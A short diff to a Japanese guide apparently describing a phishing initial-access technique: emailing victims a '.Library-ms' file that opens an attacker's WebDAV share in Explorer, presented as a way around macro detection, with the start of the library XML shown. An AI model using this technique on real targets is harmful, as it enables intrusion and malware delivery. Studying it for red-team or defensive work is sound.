@@ -136,7 +136,8 @@ Officeマクロに対するセキュリティ製品の検知やGPO（グルー�
 
 1. **第1段階（`.Library-ms` の配送と開覧）**:
    WebDAV共有に接続するよう構成した `.Library-ms` ファイル（例: `config.Library-ms`）をメール等でターゲットに送付します。被害者がWindows Explorer上でこれをダブルクリックすると、リモート共有が通常のディレクトリのように開かれます。
-  ```
+
+  ```xml
   <?xml version="1.0" encoding="UTF-8"?>
   <libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">
   <name>@windows.storage.dll,-34582</name>
